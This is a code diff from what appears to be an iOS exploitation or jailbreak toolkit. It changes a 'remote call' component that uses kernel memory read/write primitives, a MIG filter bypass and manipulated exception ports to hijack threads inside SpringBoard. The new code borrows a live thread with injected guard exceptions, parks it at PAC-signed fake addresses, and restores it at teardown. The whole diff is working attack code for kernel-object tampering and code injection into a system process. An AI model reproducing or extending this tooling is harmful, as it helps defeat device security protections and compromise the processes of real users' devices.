@@ -163,6 +163,7 @@ typedef struct RemoteCallState {
     uint64_t selfThreadAddr;
     uint32_t selfThreadCtid;
     arm_thread_state64_internal originalState;
+    arm_thread_state64_internal callOriginalState;
     uint64_t vmMap;
     uint64_t callThreadAddr;
     uint64_t trojanThreadAddr;
@@ -177,6 +178,7 @@ typedef struct RemoteCallState {
     int firstExceptionTimeoutMS;
     int stableExceptionTimeoutFloorMS;
     bool originalThreadOnly;
+    bool borrowedCallThread;
     bool vphoneBridge;
     // Two latches about a thread that is running inside SpringBoard right now.
     //
@@ -236,6 +238,7 @@ static void remote_call_pop_state(RemoteCallState *previous)
 #define g_RC_selfThreadAddr        (remote_call_current_state()->selfThreadAddr)
 #define g_RC_selfThreadCtid        (remote_call_current_state()->selfThreadCtid)
 #define g_RC_originalState         (remote_call_current_state()->originalState)
+#define g_RC_callOriginalState     (remote_call_current_state()->callOriginalState)
 #define g_RC_vmMap                 (remote_call_current_state()->vmMap)
 #define g_RC_callThreadAddr        (remote_call_current_state()->callThreadAddr)
 #define g_RC_trojanThreadAddr      (remote_call_current_state()->trojanThreadAddr)
@@ -250,6 +253,7 @@ static void remote_call_pop_state(RemoteCallState *previous)
 #define g_RC_firstExceptionTimeoutMS (remote_call_current_state()->firstExceptionTimeoutMS)
 #define g_RC_stableExceptionTimeoutFloorMS (remote_call_current_state()->stableExceptionTimeoutFloorMS)
 #define g_RC_originalThreadOnly      (remote_call_current_state()->originalThreadOnly)
+#define g_RC_borrowedCallThread      (remote_call_current_state()->borrowedCallThread)
 #define g_RC_vphoneBridge            (remote_call_current_state()->vphoneBridge)
 #define g_RC_crossingPoisoned        (remote_call_current_state()->crossingPoisoned)
 #define g_RC_wedgeKeepPorts          (remote_call_current_state()->wedgeKeepPorts)
@@ -772,6 +776,10 @@ static uint64_t rc_find_tro_slot_terminus(uint64_t kstack,
         }
     }
 
+    if (expectMask == 0) {
+        return 0;
+    }
+
     // 2. Linked FP chain walk using runtime spill offset (default -0x48).
     const int32_t fpDelta = (spillFromFP != 0) ? spillFromFP : -0x48;
     uint64_t fp = terminus_canonicalize_ptr(kread64(kstack + 0x50));
@@ -785,19 +793,15 @@ static uint64_t rc_find_tro_slot_terminus(uint64_t kstack,
         fp = nextFP;
     }
 
-    // 3. arm_kernel_saved_state x27 slot / bounded SP scan fallback.
-    if (is_kaddr_valid(kstack + 0x40) && matchesTro(kread64(kstack + 0x40))) {
-        return kstack + 0x40;
-    }
+    // 3. Bounded SP scan fallback requiring nearby argument verification.
     uint64_t scanStart = (kernelSP > 0x40) ? (kernelSP - 0x40) : kernelSP;
     uint64_t scanEnd = kernelSP + 0x240;
     for (uint64_t addr = scanStart; addr < scanEnd; addr += 8) {
         if (!is_kaddr_valid(addr)) continue;
         uint64_t v = kread64(addr);
         if (matchesTro(v)) {
-            if (expectMask &&
-                (kread64(addr + 0x18) == expectMask ||
-                 kread64(addr + 0x10) == expectMask)) {
+            if (kread64(addr + 0x18) == expectMask ||
+                kread64(addr + 0x10) == expectMask) {
                 return addr;
             }
         }
@@ -901,11 +905,12 @@ bool set_exception_port_on_thread(mach_port_t exceptionPort, uint64_t currThread
     if(useMigFilterBypass)
         usleep(100000);
 
+    uint32_t dummyOrigMutex = thread_get_mutex(g_RC_dummyThreadAddr);
     thread_set_mutex(g_RC_dummyThreadAddr, g_RC_selfThreadCtid);
 
     if (!thread_resume_wrapper(machThread))
     {
-        thread_set_mutex(g_RC_dummyThreadAddr, 0x40000000);
+        thread_set_mutex(g_RC_dummyThreadAddr, (dummyOrigMutex != g_RC_selfThreadCtid) ? dummyOrigMutex : 0x40000000U);
         pthread_cancel(pthread);
         mach_port_deallocate(mach_task_self_, machThread);
         return false;
@@ -1007,236 +1012,15 @@ bool set_exception_port_on_thread(mach_port_t exceptionPort, uint64_t currThread
         }
     }
 
-    thread_set_mutex(g_RC_dummyThreadAddr, 0x40000000);
+    thread_set_mutex(g_RC_dummyThreadAddr, (dummyOrigMutex != g_RC_selfThreadCtid) ? dummyOrigMutex : 0x40000000U);
 
     thread_set_exception_ports(g_RC_dummyThreadMach, 0, exceptionPort, EXCEPTION_STATE | MACH_EXCEPTION_CODES, ARM_THREAD_STATE64);
 
-    if(useMigFilterBypass)
+    if (useMigFilterBypass)
         usleep(100000);
 
     mach_port_deallocate(mach_task_self_, machThread);
     return success;
-}
-
-// Invoke mach thread op on remote targetThread without a target-task port.
-// Local helper calls fn(dummyMach, x1, x2, x3); while blocked we rewrite
-// dummy TRO on kstack to target TRO (same as set_exception_port_on_thread).
-// expectNearby: if non-zero, require that value at TRO+0x10 or +0x18 (arg check).
-static bool tro_swap_thread_op(uint64_t targetThread,
-                               void *fn,
-                               uint64_t x1, uint64_t x2, uint64_t x3,
-                               uint64_t expectNearby,
-                               const char *tag,
-                               bool useMigFilterBypass)
-{
-    if (!fn || !is_kaddr_valid(targetThread))
-        return false;
-    if (!g_RC_dummyThreadMach || !is_kaddr_valid(g_RC_dummyThreadAddr))
-        return false;
-
-    void *pthread_exit_addr = dlsym(RTLD_DEFAULT, "pthread_exit");
-    if (!pthread_exit_addr)
-        return false;
-
-    pthread_t pthread = NULL;
-    int createErr = pthread_create_suspended_np(&pthread, NULL, (void *(*)(void *))fn, NULL);
-    if (createErr != 0 || !pthread)
-        return false;
-    pthread_detach(pthread);
-
-    mach_port_t machThread = pthread_mach_thread_np(pthread);
-    if (!machThread) {
-        pthread_cancel(pthread);
-        return false;
-    }
-    uint64_t machThreadAddr = task_get_ipc_port_kobject(task_self(), machThread);
-    if (!is_kaddr_valid(machThreadAddr)) {
-        pthread_cancel(pthread);
-        mach_port_deallocate(mach_task_self_, machThread);
-        return false;
-    }
-
-    if (useMigFilterBypass)
-        mig_bypass_monitor_threads(g_RC_selfThreadAddr, machThreadAddr);
-
-    arm_thread_state64_internal helperState;
-    memset(&helperState, 0, sizeof(helperState));
-    mach_msg_type_number_t count = ARM_THREAD_STATE64_COUNT;
-    if (thread_get_state(machThread, ARM_THREAD_STATE64,
-                         (thread_state_t)&helperState, &count) != KERN_SUCCESS) {
-        pthread_cancel(pthread);
-        mach_port_deallocate(mach_task_self_, machThread);
-        return false;
-    }
-
-    arm_thread_state64_set_pc_fptr(helperState, fn);
-    arm_thread_state64_set_lr_fptr(helperState, pthread_exit_addr);
-    helperState.__x[0] = g_RC_dummyThreadMach;
-    helperState.__x[1] = x1;
-    helperState.__x[2] = x2;
-    helperState.__x[3] = x3;
-
-    if (useMigFilterBypass)
-        usleep(100000);
-
-    if (!thread_set_state_wrapper(machThread, machThreadAddr, &helperState)) {
-        pthread_cancel(pthread);
-        mach_port_deallocate(mach_task_self_, machThread);
-        return false;
-    }
-
-    if (useMigFilterBypass)
-        usleep(100000);
-
-    thread_set_mutex(g_RC_dummyThreadAddr, g_RC_selfThreadCtid);
-
-    if (!thread_resume_wrapper(machThread)) {
-        thread_set_mutex(g_RC_dummyThreadAddr, 0x40000000);
-        pthread_cancel(pthread);
-        mach_port_deallocate(mach_task_self_, machThread);
-        return false;
-    }
-
-    bool success = false;
-    uint64_t needleVal = g_RC_dummyThreadTro;
-    for (int i = 0; i < 15; i++) {
-        usleep(100000);
-
-        uint64_t kstack = thread_get_kstackptr(machThreadAddr);
-        if (!is_kaddr_valid(kstack))
-            continue;
-        uint64_t kernelSP = kread64(kstack + off_arm_kernel_saved_state_sp);
-        if (!is_kaddr_valid(kernelSP))
-            continue;
-
-        uint64_t slotAddr = 0;
-        if (terminus_is_active()) {
-            slotAddr = rc_find_tro_slot_terminus(kstack, kernelSP, needleVal, expectNearby);
-            if (!slotAddr)
-                continue;
-        } else {
-            uint64_t pageBase = trunc_page(kernelSP) + 0x3000ULL;
-            if (!is_kaddr_valid(pageBase))
-                continue;
-            char dataBuff[0x1000];
-            memset(dataBuff, 0, sizeof(dataBuff));
-            kreadbuf(pageBase, dataBuff, sizeof(dataBuff));
-
-            void *match = memmem(dataBuff, sizeof(dataBuff), &needleVal, sizeof(needleVal));
-            if (!match)
-                continue;
-            size_t foundOffset = (size_t)((uint8_t *)match - (uint8_t *)dataBuff);
-            uint64_t found = (uint64_t)foundOffset + 0x3000ULL;
-
-            if (expectNearby) {
-                uint64_t v1 = kread64(trunc_page(kernelSP) + found + 0x18ULL);
-                uint64_t v2 = kread64(trunc_page(kernelSP) + found + 0x10ULL);
-                if (v1 != expectNearby && v2 != expectNearby)
-                    continue;
-            }
-            slotAddr = trunc_page(kernelSP) + found;
-        }
-
-        if (thread_get_task(targetThread) != g_RC_taskAddr)
-            continue;
-        uint64_t tro = thread_get_t_tro(targetThread);
-        if (!is_kaddr_valid(tro))
-            continue;
-        uint64_t slotNow = kread64(slotAddr);
-        if (slotNow != g_RC_dummyThreadTro &&
-            terminus_canonicalize_ptr(slotNow) != terminus_canonicalize_ptr(g_RC_dummyThreadTro))
-            continue;
-        if (!rc_patch_tro_slot(slotAddr, g_RC_dummyThreadTro, tro))
-            continue;
-        success = true;
-        RC_DIAG("TRO %s: swapped %#llx", tag ? tag : "op", (unsigned long long)tro);
-        break;
-    }
-
-    // Match set_exception_port_on_thread: unlock dummy mutex and return.
-    // Do NOT pthread_join — on TRO miss the helper stays blocked in
-    // thread_suspend/set_state and join hangs forever (log 16:13: main @0x201
-    // WATCHDOG while parked waiting for this return).
-    thread_set_mutex(g_RC_dummyThreadAddr, 0x40000000);
-    if (useMigFilterBypass)
-        usleep(100000);
-    mach_port_deallocate(mach_task_self_, machThread);
-    if (!success)
-        RC_DIAG("TRO %s: failed to locate/swap TRO", tag ? tag : "op");
-    return success;
-}
-
-// Park remote thread at FAKE_PC/LR with no target-task port:
-// suspend → set_state(park) → resume (faults into secondExceptionPort).
-static bool park_remote_thread_via_tro_swap(uint64_t targetThread,
-                                            uint64_t signedPC,
-                                            uint64_t signedLR,
-                                            bool useMigFilterBypass)
-{
-    if (!is_kaddr_valid(targetThread)) {
-        RC_DIAG("TRO park: invalid target %#llx", (unsigned long long)targetThread);
-        return false;
-    }
-
-    void *thread_suspend_addr = dlsym(RTLD_DEFAULT, "thread_suspend");
-    void *thread_set_state_addr = dlsym(RTLD_DEFAULT, "thread_set_state");
-    void *thread_resume_addr = dlsym(RTLD_DEFAULT, "thread_resume");
-    if (!thread_suspend_addr || !thread_set_state_addr || !thread_resume_addr) {
-        RC_DIAG("TRO park: missing suspend/set_state/resume");
-        return false;
-    }
-
-    arm_thread_state64_internal park = {0};
-    park.__pc = signedPC;
-    park.__lr = signedLR;
-    park.__sp = g_RC_originalState.__sp;
-    park.__fp = g_RC_originalState.__fp;
-    park.__flags = g_RC_originalState.__flags;
-
-    arm_thread_state64_internal *stateBuf =
-        (arm_thread_state64_internal *)malloc(sizeof(park));
-    if (!stateBuf) {
-        RC_DIAG("TRO park: malloc stateBuf failed");
-        return false;
-    }
-    memcpy(stateBuf, &park, sizeof(park));
-
-    // Mark target as in-exception so set_state is accepted (same as wrapper).
-    uint16_t options = thread_get_options(targetThread);
-    thread_set_options(targetThread, (uint16_t)(options | TH_IN_MACH_EXCEPTION));
-
-    bool ok = tro_swap_thread_op(targetThread, thread_suspend_addr,
-                                 0, 0, 0, 0, "suspend", useMigFilterBypass);
-    if (!ok) {
-        RC_DIAG("TRO park: suspend failed");
-        thread_set_options(targetThread, options);
-        free(stateBuf);
-        return false;
-    }
-
-    ok = tro_swap_thread_op(targetThread, thread_set_state_addr,
-                            ARM_THREAD_STATE64,
-                            (uint64_t)(uintptr_t)stateBuf,
-                            ARM_THREAD_STATE64_COUNT,
-                            ARM_THREAD_STATE64,
-                            "set_state", useMigFilterBypass);
-    thread_set_options(targetThread, options);
-    if (!ok) {
-        RC_DIAG("TRO park: set_state failed — best-effort resume");
-        (void)tro_swap_thread_op(targetThread, thread_resume_addr,
-                                 0, 0, 0, 0, "resume_fail", useMigFilterBypass);
-        free(stateBuf);
-        return false;
-    }
-
-    ok = tro_swap_thread_op(targetThread, thread_resume_addr,
-                            0, 0, 0, 0, "resume", useMigFilterBypass);
-    free(stateBuf);
-    if (!ok) {
-        RC_DIAG("TRO park: resume failed");
-        return false;
-    }
-    return true;
 }
 
 void sign_state(uint64_t signingThread, arm_thread_state64_internal *state, uint64_t pc, uint64_t lr)
@@ -1837,6 +1621,40 @@ static void fail_after_creator_park(RemoteCallInitFailure why, int targetPid)
 static bool rc_synthetic_thread_still_in_target(uint64_t taskAddr, uint64_t threadAddr, int maxAttempts);
 static bool rc_try_kill_parked_synthetic_thread(int waitTimeoutMS, int pollAttempts);
 
+static bool rc_release_parked_call_thread(int waitTimeoutMS, int pollAttempts)
+{
+    if (!g_RC_taskAddr || !g_RC_callThreadAddr || !g_RC_trojanThreadAddr ||
+        !MACH_PORT_VALID(g_RC_secondExceptionPort)) {
+        return false;
+    }
+    if (g_RC_borrowedCallThread) {
+        ExceptionMessage exc;
+        if (!wait_exception(g_RC_secondExceptionPort, &exc, waitTimeoutMS, false)) {
+            return false;
+        }
+        if (!exception_state_is_sane(&exc)) {
+            return false;
+        }
+        const uint64_t faultPC = native_strip(exc.threadState.__pc);
+        if (faultPC != FAKE_PC_TROJAN && faultPC != FAKE_LR_TROJAN) {
+            return false;
+        }
+        arm_thread_state64_internal restore = g_RC_callOriginalState;
+        restore.__flags = exc.threadState.__flags;
+        uint64_t restorePC = terminus_is_active() ? native_strip(restore.__pc) : restore.__pc;
+        uint64_t restoreLR = terminus_is_active() ? native_strip(restore.__lr) : restore.__lr;
+        sign_state(g_RC_trojanThreadAddr, &restore, restorePC, restoreLR);
+        rc_prepare_exception_reply(g_RC_callThreadAddr);
+        reply_with_state(&exc, &restore);
+        g_RC_borrowedCallThread = false;
+        memset(&g_RC_callOriginalState, 0, sizeof(g_RC_callOriginalState));
+        RC_DIAG("restored borrowed call thread 0x%llx to original state",
+                (unsigned long long)g_RC_callThreadAddr);
+        return true;
+    }
+    return rc_try_kill_parked_synthetic_thread(waitTimeoutMS, pollAttempts);
+}
+
 void abandon_remote_call_internal(void) {
     if (g_RC_vphoneBridge) {
         g_RC_vphoneBridge = false;
@@ -1846,13 +1664,11 @@ void abandon_remote_call_internal(void) {
         return;
     }
 
-    // Before abandoning a synthetic thread parked on 0x301/0x401 inside
-    // SpringBoard, do a quick non-blocking/short check to see if it is parked
-    // and can cleanly run pthread_exit. That avoids leaving an orphaned 0x401
-    // thread inside SpringBoard across rebuilds or app exit.
+    // Before abandoning a call thread parked on 0x301/0x401 inside target,
+    // restore it (if borrowed) or ask synthetic thread to exit cleanly.
     if (g_RC_creatingExtraThread && g_RC_callThreadAddr && g_RC_taskAddr &&
         MACH_PORT_VALID(g_RC_secondExceptionPort) && g_RC_trojanThreadAddr) {
-        if (rc_try_kill_parked_synthetic_thread(150, 10)) {
+        if (rc_release_parked_call_thread(150, 10)) {
             g_RC_callThreadAddr = 0;
         }
     }
@@ -1896,6 +1712,8 @@ void abandon_remote_call_internal(void) {
     g_RC_pid = 0;
     g_RC_success = false;
     g_RC_creatingExtraThread = false;
+    g_RC_borrowedCallThread = false;
+    memset(&g_RC_callOriginalState, 0, sizeof(g_RC_callOriginalState));
     g_RC_vphoneBridge = false;
     g_RC_trojanMem = 0;
     g_RC_threadList = [NSMutableArray new];
@@ -2014,11 +1832,11 @@ int destroy_remote_call_internal(void) {
         g_RC_trojanMem = 0;
     }
     if (g_RC_creatingExtraThread) {
-        if (!rc_try_kill_parked_synthetic_thread(1000, 25)) {
+        if (!rc_release_parked_call_thread(1000, 25)) {
             if (g_RC_callThreadAddr && g_RC_taskAddr &&
                 rc_synthetic_thread_still_in_target(g_RC_taskAddr, g_RC_callThreadAddr, 15)) {
                 g_RC_wedgeKeepPorts = true;
-                NSLog(@"[PUSH-KEEP] destroy: synthetic thread 0x%llx is still inside the target after pthread_exit — keeping both exception ports armed",
+                NSLog(@"[PUSH-KEEP] destroy: call thread 0x%llx is still parked — keeping both exception ports armed",
                       (unsigned long long)g_RC_callThreadAddr);
             }
         }
@@ -2080,6 +1898,8 @@ int destroy_remote_call_internal(void) {
     g_RC_pid = 0;
     g_RC_success = false;
     g_RC_creatingExtraThread = false;
+    g_RC_borrowedCallThread = false;
+    memset(&g_RC_callOriginalState, 0, sizeof(g_RC_callOriginalState));
     // The original thread is back, so nothing of ours is left in SpringBoard to
     // poison or to protect. This is also the teardown that releases any ports a
     // wedged abandon had to keep.
@@ -2707,6 +2527,20 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
 
     NSLog(@"[RemoteCall] Thread trapped — hijacking execution inside %s.", process);
     memcpy(&g_RC_originalState, &exc.threadState, sizeof(arm_thread_state64_internal));
+    if (terminus_is_active() && off_thread_options != 0) {
+        uint64_t trappedAddr = 0;
+        unsigned trappedMatches = 0;
+        for (NSNumber *t in g_RC_threadList) {
+            uint64_t addr = t.unsignedLongLongValue;
+            if (thread_get_options(addr) & TH_IN_MACH_EXCEPTION_BIT) {
+                trappedAddr = addr;
+                trappedMatches++;
+            }
+        }
+        if (trappedMatches == 1 && is_kaddr_valid(trappedAddr)) {
+            g_RC_trojanThreadAddr = trappedAddr;
+        }
+    }
     RC_DIAG("trap1 process=%s firstThread=0x%llx trojan=0x%llx "
             "excPC=0x%llx excLR=0x%llx excSP=0x%llx flags=0x%x code=%llu/%llu injected=%lu",
             process,
@@ -2959,42 +2793,35 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
         }
     }
 
-    if(useMigFilterBypass)
-        mig_bypass_resume();
-
-    rc_disable_user_jop(g_RC_callThreadAddr);
-    if (!set_exception_port_on_thread(secondExceptionPort, g_RC_callThreadAddr, useMigFilterBypass)) {
-        printf("[%s:%d] Failed set exc port on new thread, retrying...\n", __FUNCTION__, __LINE__);
-        if (g_RC_dummyThread) pthread_cancel(g_RC_dummyThread);
-        if (MACH_PORT_VALID(g_RC_dummyThreadMach)) {
-            mach_port_deallocate(mach_task_self_, g_RC_dummyThreadMach);
-        }
-        pthread_create_suspended_np(&dummyThread, NULL, (void *(*)(void *))dummyFunc, NULL);
-        g_RC_dummyThread = dummyThread;
-        g_RC_dummyThreadMach = pthread_mach_thread_np(dummyThread);
-        g_RC_dummyThreadAddr = task_get_ipc_port_kobject(selfTask, g_RC_dummyThreadMach);
-        g_RC_dummyThreadTro  = kread64(g_RC_dummyThreadAddr + off_thread_t_tro);
-        sleep(1);
-        if (!set_exception_port_on_thread(secondExceptionPort, g_RC_callThreadAddr, useMigFilterBypass)) {
-            if(useMigFilterBypass)
-                mig_bypass_pause();
-            // Original still parked at FAKE_PC — restore before tear-down.
-            RC_DIAG("set exc port on synthetic thread failed after retry");
-            fail_after_creator_park(RemoteCallInitFailureCallThread, targetPid);
-            return -1;
-        }
-    }
-
-    if(useMigFilterBypass)
-        mig_bypass_pause();
-
     if (callThreadPort && createdSuspended) {
-        // Fresh suspended pthread whose creation-time PC is signed 0x301.
-        // There is deliberately no thread_set_state park here: releasing the
-        // thread IS the park. The removed block set state via remote_write into
-        // SB heap + a remote thread_set_state, and that never took --
-        // thread_set_state returned kr=0 while the resumed thread still ran the
-        // start routine with sp=0 (SB IPS 2026-09-26 06:21:04).
+        if (useMigFilterBypass)
+            mig_bypass_resume();
+
+        rc_disable_user_jop(g_RC_callThreadAddr);
+        if (!set_exception_port_on_thread(secondExceptionPort, g_RC_callThreadAddr, useMigFilterBypass)) {
+            printf("[%s:%d] Failed set exc port on new thread, retrying...\n", __FUNCTION__, __LINE__);
+            if (g_RC_dummyThread) pthread_cancel(g_RC_dummyThread);
+            if (MACH_PORT_VALID(g_RC_dummyThreadMach)) {
+                mach_port_deallocate(mach_task_self_, g_RC_dummyThreadMach);
+            }
+            pthread_create_suspended_np(&dummyThread, NULL, (void *(*)(void *))dummyFunc, NULL);
+            g_RC_dummyThread = dummyThread;
+            g_RC_dummyThreadMach = pthread_mach_thread_np(dummyThread);
+            g_RC_dummyThreadAddr = task_get_ipc_port_kobject(selfTask, g_RC_dummyThreadMach);
+            g_RC_dummyThreadTro  = kread64(g_RC_dummyThreadAddr + off_thread_t_tro);
+            sleep(1);
+            if (!set_exception_port_on_thread(secondExceptionPort, g_RC_callThreadAddr, useMigFilterBypass)) {
+                if (useMigFilterBypass)
+                    mig_bypass_pause();
+                RC_DIAG("set exc port on synthetic thread failed after retry");
+                fail_after_creator_park(RemoteCallInitFailureCallThread, targetPid);
+                return -1;
+            }
+        }
+
+        if (useMigFilterBypass)
+            mig_bypass_pause();
+
         RC_DIAG("resuming synthetic call thread (creation-time PC=0x%llx)",
                 (unsigned long long)remoteCrashSigned);
         uint64_t ret = do_remote_call_temp(100, "thread_resume", callThreadPort, 0, 0, 0, 0, 0, 0, 0);
@@ -3004,37 +2831,100 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
             fail_after_creator_park(RemoteCallInitFailureThreadResume, targetPid);
             return -1;
         }
+        g_RC_borrowedCallThread = false;
     } else {
-        // Either no SB port at all, or the port came from reusing thread[1] (iOS
-        // 26 path, where no fresh pthread was created). Neither has a
-        // creation-time PC of 0x301, so both need an explicit park via TRO-swap
-        // thread_set_state (same mechanism as set_exception_port_on_thread).
-        // Never originalThreadOnly.
-        if (callThreadPort) {
-            // The reuse path above already took a suspend on this thread via its
-            // SB port. park_remote_thread_via_tro_swap does its own balanced
-            // suspend/set_state/resume, so drop that extra suspend first --
-            // otherwise the thread stays suspended forever.
-            do_remote_call_temp(100, "thread_resume", callThreadPort, 0, 0, 0, 0, 0, 0, 0);
+        // Park an active non-signer thread via EXC_GUARD on secondExceptionPort,
+        // avoiding TRO-swap on thread_suspend/set_state/resume (which only operate
+        // on thread_t, not t_tro).
+        NSMutableArray<NSNumber *> *candidates = [NSMutableArray new];
+        NSArray<NSNumber *> *allThreads = collect_all_task_threads(g_RC_taskAddr);
+        for (NSNumber *n in g_RC_threadList) {
+            uint64_t a = n.unsignedLongLongValue;
+            if (is_kaddr_valid(a) && a != g_RC_trojanThreadAddr && a != firstThread &&
+                ![candidates containsObject:n]) {
+                [candidates addObject:n];
+            }
         }
-        arm_thread_state64_internal park = {0};
-        park.__sp = g_RC_originalState.__sp;
-        park.__fp = g_RC_originalState.__fp;
-        park.__flags = g_RC_originalState.__flags;
-        sign_state(g_RC_trojanThreadAddr, &park, FAKE_PC_TROJAN, FAKE_LR_TROJAN);
-        RC_DIAG("TRO-swap park thread[1]=0x%llx pc=0x%llx lr=0x%llx",
-                (unsigned long long)g_RC_callThreadAddr,
-                (unsigned long long)park.__pc,
-                (unsigned long long)park.__lr);
-        RC_DIAG("TRO-swap park begin (no join; fail restores main)");
-        if (!park_remote_thread_via_tro_swap(g_RC_callThreadAddr, park.__pc, park.__lr,
-                                             useMigFilterBypass)) {
-            RC_DIAG("TRO-swap park failed — restoring main @0x201");
+        for (NSNumber *n in allThreads) {
+            uint64_t a = n.unsignedLongLongValue;
+            if (is_kaddr_valid(a) && a != g_RC_trojanThreadAddr && a != firstThread &&
+                ![candidates containsObject:n]) {
+                [candidates addObject:n];
+            }
+        }
+        if (firstThread && is_kaddr_valid(firstThread) && firstThread != g_RC_trojanThreadAddr &&
+            ![candidates containsObject:@(firstThread)]) {
+            [candidates addObject:@(firstThread)];
+        }
+
+        if (useMigFilterBypass)
+            mig_bypass_resume();
+
+        bool parkedBorrowed = false;
+        NSUInteger maxTry = candidates.count < 16 ? candidates.count : 16;
+        for (NSUInteger ci = 0; ci < maxTry; ci++) {
+            uint64_t cand = candidates[ci].unsignedLongLongValue;
+            if (thread_get_task(cand) != g_RC_taskAddr) continue;
+
+            if (!set_exception_port_on_thread(secondExceptionPort, cand, useMigFilterBypass)) {
+                RC_DIAG("borrowed-park[%lu] thread=0x%llx set_exc_port failed",
+                        (unsigned long)ci, (unsigned long long)cand);
+                continue;
+            }
+            if (!inject_guard_exception(cand, guardCode)) {
+                RC_DIAG("borrowed-park[%lu] thread=0x%llx inject_guard failed",
+                        (unsigned long)ci, (unsigned long long)cand);
+                continue;
+            }
+
+            ExceptionMessage callExc = {0};
+            if (!wait_exception(secondExceptionPort, &callExc, 400, false)) {
+                clear_guard_exception(cand);
+                // Reap any boundary trap and return unchanged so candidate isn't wedged.
+                ExceptionMessage late = {0};
+                while (wait_exception(secondExceptionPort, &late, 20, false)) {
+                    rc_prepare_exception_reply(cand);
+                    reply_with_state(&late, &late.threadState);
+                }
+                RC_DIAG("borrowed-park[%lu] thread=0x%llx idle/timeout",
+                        (unsigned long)ci, (unsigned long long)cand);
+                continue;
+            }
+
+            clear_guard_exception(cand);
+            if (!exception_state_is_sane(&callExc)) {
+                RC_DIAG("borrowed-park[%lu] thread=0x%llx insane state, skipping",
+                        (unsigned long)ci, (unsigned long long)cand);
+                continue;
+            }
+
+            g_RC_callOriginalState = callExc.threadState;
+            g_RC_borrowedCallThread = true;
+            g_RC_callThreadAddr = cand;
+
+            arm_thread_state64_internal park = callExc.threadState;
+            sign_state(g_RC_trojanThreadAddr, &park, FAKE_PC_TROJAN, FAKE_LR_TROJAN);
+            rc_prepare_exception_reply(cand);
+            reply_with_state(&callExc, &park);
+
+            RC_DIAG("borrowed-park[%lu] OK thread=0x%llx pc=0x%llx lr=0x%llx",
+                    (unsigned long)ci,
+                    (unsigned long long)cand,
+                    (unsigned long long)park.__pc,
+                    (unsigned long long)park.__lr);
+            parkedBorrowed = true;
+            break;
+        }
+
+        if (useMigFilterBypass)
+            mig_bypass_pause();
+
+        if (!parkedBorrowed) {
+            RC_DIAG("borrowed-park exhausted %lu candidates — restoring main @0x201",
+                    (unsigned long)maxTry);
             fail_after_creator_park(RemoteCallInitFailureCallThread, targetPid);
             return -1;
         }
-        parkedViaGuard = true; // reused flag: parked without SB port
-        RC_DIAG("parked thread[1] at 0x301 via TRO-swap set_state (no port)");
     }
     (void)parkedViaGuard;
 
